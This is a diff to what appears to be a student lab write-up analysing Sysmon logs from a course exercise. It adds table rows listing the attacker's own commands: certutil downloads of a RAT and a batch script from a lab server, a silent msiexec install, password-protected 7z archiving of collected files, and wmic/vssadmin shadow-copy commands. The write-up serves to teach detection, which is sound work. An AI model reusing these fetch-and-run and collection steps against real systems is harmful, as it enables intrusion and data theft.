@@ -415,13 +415,14 @@ dir C:\temp\sysmon.evtx
 
 1. Create a table listing each significant execution found in the Sysmon logs: Timestamp, Process Name, Parent Process, and Command Line Arguments.
 
-| # | Timestamp | Process Name - og filename | Parent Process - parent image | CMD Line Arguments |
-|---|---|---|---|---|
-| 1 | 6:21:52 AM | msiexec.exe | rat1.exe | msiexec.exe /quiet /package C:\Users\CHAMPU~1\AppData\Local\Temp\phnYIKIdYmi.msi |
-| 2 | 6:14:25 AM| CertUtil.exe | cmd.exe | certutil -urlcache -f http://10.0.17.25:8000/rat1.exe C:\Users\champuser\Desktop\ratl.exe |
-| 3 | getprivs | Privileges the champuser token holds |
-| 4 | ipconfig | Network interfaces, the (target) `10.0.17.50` address, subnet, gateway |
-| 5 | ps | Running processes with PIDs and the account they run as |
+| # | Ctrl+F Keyword | Timestamp | Process Name - og filename | Parent Process - parent image | CMD Line Arguments |
+|---|---|---|---|---|---|
+| 1 | rat1 | 6:21:52 AM | msiexec.exe | rat1.exe | msiexec.exe /quiet /package C:\Users\CHAMPU~1\AppData\Local\Temp\phnYIKIdYmi.msi |
+| 2 | certutil | 6:14:25 AM | CertUtil.exe | cmd.exe | certutil -urlcache -f http://10.0.17.25:8000/rat1.exe C:\Users\champuser\Desktop\ratl.exe |
+| 3 | 7z | 9:53:09 PM | 7z.exe | cmd.exe | 7z.exe a -pSec335 C:\week6\enum_w6.7z C:\week6\*.txt |
+| 4 | enumerate_w6 | 9:40:33 PM | CertUtil.exe | cmd.exe | certutil -urlcache -f http://10.0.17.25:8000/enumerate_w6.bat C:\week6\enumerate_w6.bat |
+| 5 | wmic | 6:30:52 AM | wmic.exe | cmd.exe | C:\Windows\Sysnative|wbem\wmic.exe shadowcopy call create Volume='C:\' |
+| 6 | vssadmin | 6:31:40 AM | VSSADMIN.EXE | cmd.exe | C:\Windows\Sysnative\vssadmin.exe list shadows |
 
 2. Provide an analysis of which executions were likely detected by standard security monitoring and which were not.
 3. Suggest one improvement to the detection logic or one change to your TTPs that would have reduced the likelihood of detection for a specific phase.
